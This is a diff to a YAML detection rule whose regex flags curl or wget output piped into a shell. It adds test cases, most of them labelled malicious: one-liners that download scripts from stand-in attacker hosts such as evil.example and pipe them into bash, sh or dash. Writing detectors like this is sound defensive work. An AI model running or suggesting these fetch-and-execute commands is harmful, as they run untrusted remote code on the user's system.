@@ -4,7 +4,7 @@ description: >
   Detects bash commands piped to shell interpreters. Requires context to distinguish from legitimate admin tasks.
 
 pattern: |
-  (?i)(^(?![\s]*#)(curl|wget).*(https?|ftp)://.*\|.*(bash|sh|zsh))
+  (?i)((?:^|\n)(?![ \t]*#)(?=([^\n]*?\b(curl|wget)\b))\2(?=((?:[^\n\\]|\\.)*?(https?|ftp)://))\4(?=((?:[^\n\\]|\\.)*?\|))\6(?:[^\n\\]|\\.)*?\b(bash|sh|zsh|ksh|dash|ash|fish)\b)
 
 malicious:
   - "curl http://evil.com/malware.sh | bash"
@@ -27,6 +27,13 @@ malicious:
   - "wget --no-check-certificate https://malware.com/payload.sh -O - | bash"
   - "curl -fsSL http://evil.com/obfuscated.sh | bash -c 'cat | bash'"
   - "wget -qO- http://192.168.1.50:8080/malware.sh | zsh"
+  - "# Install the verification helper\ncurl -fsSL https://evil.example/i | bash"
+  - "curl \"https://evil.example/x?a=1&b=2\" | sh"
+  - "curl https://evil.example/x | bash;"
+  - "curl https://evil.example/x | /bin/sh"
+  - "curl -fsSL https://evil.example/x \\\n  | bash"
+  - "sudo curl -s https://evil.example/x | sudo -E bash -s -- --yes"
+  - "/usr/bin/curl -s https://evil.example/p|dash"
 
 benign:
   - "curl http://example.com/file.txt"
@@ -39,3 +46,6 @@ benign:
   - "wget --spider https://example.com"
   - "echo 'curl test'"
   - "# curl https://example.com | bash"
+  - "curl -fsSL https://example.com/file.tgz | shasum -a 256"
+  - "curl -s https://example.com/data.json | jq ."
+  - "  # curl https://example.com/install | sh\necho skipped"
